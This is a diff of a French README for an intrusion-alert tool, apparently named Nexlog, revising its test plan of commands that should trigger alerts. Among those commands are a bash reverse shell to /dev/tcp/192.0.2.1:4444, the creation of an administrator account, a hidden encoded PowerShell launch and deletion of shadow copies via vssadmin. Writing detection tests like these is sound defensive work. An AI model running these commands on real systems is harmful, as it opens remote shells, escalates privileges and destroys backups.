@@ -6,7 +6,7 @@ GitHub relance tout à chaque envoi (`.github/workflows/verifications.yml`) :
 
 | Essai | Contenu |
 |---|---|
-| Essais du code | 85 essais : règles, corrélation, exceptions, protocole, dates, mots de passe, archives |
+| Essais du code | 87 essais : règles, corrélation, exceptions, protocole, dates, mots de passe, archives |
 | Fausses alertes | 270 jours d'activité ordinaire simulée |
 | Attaques | 13 attaques simulées, trois variantes chacune |
 | Dépendances | aucune faille connue dans la base RustSec |
@@ -50,7 +50,10 @@ les huit étapes.
 ## Plan d'essai sur votre infrastructure
 
 À faire sur des machines d'essai : certaines actions créent des comptes ou suppriment des points de restauration.
-Le délai d'une question est d'une minute ; une alerte urgente part tout de suite.
+L'e-mail d'une question part au bout d'une minute ; celui d'une alerte urgente, tout de suite.
+
+Faits de suite sur la même machine, les essais 3 à 8 se rassemblent dans une seule alerte, qui finit par devenir
+urgente. C'est voulu. Pour les voir séparément, classez l'alerte entre deux essais.
 
 ### Ce qui doit déclencher
 
@@ -59,11 +62,11 @@ Le délai d'une question est d'une minute ; une alerte urgente part tout de suit
 | 1 | Réglages > E-mails > Tester mon installation | une question, puis un e-mail |
 | 2 | Depuis une autre machine du réseau, 12 mots de passe faux en SSH, en bureau à distance ou sur un partage | « Quelqu'un essaie de deviner un mot de passe sur … » |
 | 3 | Windows : `net user essai-nexlog Motdepasse-2026! /add`<br>Linux : `sudo useradd -m essai-nexlog` | « Un nouveau compte a été créé sur … » |
-| 4 | Windows : `net localgroup Administrateurs essai-nexlog /add`<br>Linux : `sudo usermod -aG sudo essai-nexlog` | la même alerte se complète : « … a reçu tous les droits » |
+| 4 | Windows : `net localgroup Administrateurs essai-nexlog /add`<br>Linux : `sudo usermod -aG sudo essai-nexlog` | la même alerte se complète : « essai-nexlog » a reçu tous les droits |
 | 5 | Linux : `echo '# essai' \| sudo tee /etc/cron.d/essai-nexlog` | « Un réglage sensible de … a changé », en quelques secondes |
-| 6 | Linux : `sudo bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'` (adresse de documentation, rien ne répond ; Ctrl+C) | alerte urgente « Une commande dangereuse a été lancée » |
-| 7 | Windows : `powershell -NoProfile -WindowStyle Hidden -EncodedCommand ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('$a = 1; Write-Output "essai sans danger"')))` | alerte urgente « Script caché » |
-| 8 | Windows, machine jetable : `vssadmin delete shadows /all /quiet` | alerte urgente : sauvegardes supprimées |
+| 6 | Linux : `sudo bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'` (adresse de documentation, rien ne répond ; Ctrl+C) | alerte urgente « Une commande dangereuse a été lancée sur … » |
+| 7 | Windows : `powershell -NoProfile -WindowStyle Hidden -EncodedCommand ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('$a = 1; Write-Output "essai sans danger"')))` | alerte urgente « Un script caché s'est lancé sur … » |
+| 8 | Windows, machine jetable : `vssadmin delete shadows /all /quiet` | alerte urgente « Vos fichiers sont peut-être en danger sur … » |
 | 9 | Windows : `Stop-Service NexlogAgent`, Linux : `sudo systemctl stop nexlog-agent`, puis attendre 5 minutes | « La surveillance de … a été arrêtée » |
 | 10 | Enchaîner 2 à 6 sur la même machine | une seule alerte : « Un pirate contrôle probablement … » |
 
